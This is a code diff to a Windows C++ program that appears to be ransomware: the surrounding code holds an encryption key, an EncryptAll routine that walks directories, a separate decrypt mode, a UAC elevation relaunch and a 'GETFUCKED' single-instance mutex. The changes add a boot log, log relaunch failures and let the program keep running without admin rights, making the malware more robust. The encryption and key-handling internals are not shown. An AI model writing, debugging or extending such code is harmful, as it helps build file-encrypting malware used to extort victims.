@@ -69,6 +69,7 @@ static std::atomic<int>  g_failed(0);
 static std::mutex        g_logMx;
 static std::wstring      g_root;
 static std::wstring      g_docs;
+static std::wstring      g_bootLog;
 static BYTE              g_key[32];
 static std::string       g_token;
 static ULONGLONG         g_start = 0;
@@ -138,6 +139,7 @@ static void Log(const char* fmt, ...) {
     std::lock_guard<std::mutex> lk(g_logMx);
     std::string line = Now() + " " + body + "\r\n";
     OutputDebugStringA(line.c_str());
+
     HANDLE h = CreateFileW((g_root + L"\\log.txt").c_str(), FILE_APPEND_DATA, FILE_SHARE_READ,
                            NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
     if (h != INVALID_HANDLE_VALUE) {
@@ -145,6 +147,16 @@ static void Log(const char* fmt, ...) {
         DWORD w = 0;
         WriteFile(h, line.data(), (DWORD)line.size(), &w, NULL);
         CloseHandle(h);
+    }
+    if (!g_bootLog.empty()) {
+        HANDLE b = CreateFileW(g_bootLog.c_str(), FILE_APPEND_DATA, FILE_SHARE_READ,
+                               NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (b != INVALID_HANDLE_VALUE) {
+            SetFilePointer(b, 0, NULL, FILE_END);
+            DWORD w = 0;
+            WriteFile(b, line.data(), (DWORD)line.size(), &w, NULL);
+            CloseHandle(b);
+        }
     }
 }
 
@@ -226,7 +238,7 @@ static bool IsElevated() {
     CloseHandle(t);
     return r;
 }
-static void RelaunchElevated() {
+static bool RelaunchElevated() {
     wchar_t self[MAX_PATH] = { 0 };
     GetModuleFileNameW(NULL, self, MAX_PATH);
     SHELLEXECUTEINFOW si{};
@@ -236,11 +248,13 @@ static void RelaunchElevated() {
     si.lpFile = self;
     si.lpParameters = L"/e";
     si.nShow = SW_SHOWNORMAL;
-    if (ShellExecuteExW(&si)) {
-        if (si.hProcess) CloseHandle(si.hProcess);
-        Sleep(600);
-        ExitProcess(0);
+    if (!ShellExecuteExW(&si)) {
+        Log("relaunch FAIL %lu", GetLastError());
+        return false;
     }
+    if (si.hProcess) CloseHandle(si.hProcess);
+    Log("relaunched elevated");
+    return true;
 }
 
 // ------------------------------------------------------------
@@ -970,6 +984,7 @@ static void EncryptAll() {
         wcsncpy_s(up, MAX_PATH, alt.c_str(), _TRUNCATE);
     }
     std::wstring base = up;
+    Log("enc start %s", W2A(base).c_str());
 
     std::vector<std::wstring> stack;
     stack.push_back(base);
@@ -1314,10 +1329,16 @@ static void StageOne() {
     wchar_t self[MAX_PATH] = { 0 };
     GetModuleFileNameW(NULL, self, MAX_PATH);
 
-    if (!IsElevated()) { RelaunchElevated(); return; }
+    if (!IsElevated()) {
+        if (RelaunchElevated()) return;
+        Log("continuing without admin");
+    }
 
-    g_root = TempDir() + L"gf_" + std::to_wstring(GetTickCount64());
-    MkDir(g_root);
+    HANDLE mx = CreateMutexW(NULL, FALSE, L"Global\\GETFUCKED_RUN");
+    if (GetLastError() == ERROR_ALREADY_EXISTS) {
+        Log("already running, exit");
+        return;
+    }
 
     Log("=== GETFUCKED ===");
     GenKey();
@@ -1358,16 +1379,17 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     srand((unsigned)GetTickCount64());
     CoInitialize(NULL);
 
-    if (IsDecryptMode()) {
+    bool dec = IsDecryptMode();
+    g_bootLog = TempDir() + L"gf_boot.txt";
+    g_root = TempDir() + (dec ? L"dec_" : L"gf_") + std::to_wstring(GetTickCount64());
+    MkDir(g_root);
+    Log("boot pid=%lu decrypt=%d elevated=%d", GetCurrentProcessId(), dec ? 1 : 0, IsElevated() ? 1 : 0);
+
+    if (dec) {
         g_docs = Known(CSIDL_PERSONAL);
-        g_root = TempDir() + L"dec_" + std::to_wstring(GetTickCount64());
-        MkDir(g_root);
         DoDecrypt();
         return 0;
     }
-
-    HANDLE mx = CreateMutexW(NULL, FALSE, L"Global\\GETFUCKED_MTX");
-    if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
 
     StageOne();
     return 0;
